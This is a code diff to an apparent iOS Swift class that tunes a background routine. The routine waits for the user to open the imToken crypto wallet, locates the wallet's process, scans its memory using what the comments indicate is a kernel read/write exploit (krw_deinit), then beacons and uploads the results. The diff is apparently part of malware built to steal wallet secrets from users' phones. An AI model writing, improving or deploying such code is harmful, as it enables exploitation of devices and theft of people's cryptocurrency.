@@ -601,19 +601,13 @@ final class HZModel: ObservableObject {
             guard let self = self else { return }
             // 074：后台窗口只跑一次限时扫描（scanTimeLimit=18s）→ 结束后立刻 krw_deinit + 上传；不再起第二轮，避免被后台到期截断留下未还原的 socket carrier 状态（sbflush panic）
             self.bgBeacon("start")
-            // 079: 用户从主屏切到 imToken 并解锁要几秒：先等 4 秒再开始第一次扫描
+            // 080: 等 4 秒让用户切到 imToken；brute 先在自身 pid 附近多轮轮询等 token 进程出现，再扫描
             Thread.sleep(forTimeInterval: 4.0)
-            let deadline = Date().addingTimeInterval(24)
-            while Date() < deadline {
-                let remaining = deadline.timeIntervalSinceNow
-                if remaining < 6 { break }
-                HZMem.scanTimeLimit = max(3, min(18, remaining - 4))
-                self.oneMemScan(cfg: cfg)
-                if !HZMem.lastHits.isEmpty { break }
-                if Date() >= deadline { break }
-                Thread.sleep(forTimeInterval: 1.0)
-            }
+            HZMem.bruteWaitBudget = 8
+            HZMem.scanTimeLimit = 12
+            self.oneMemScan(cfg: cfg)
             HZMem.scanTimeLimit = 18
+            HZMem.bruteWaitBudget = 0
             self.bgBeacon("done")
             self.bgScanActive = false
         }
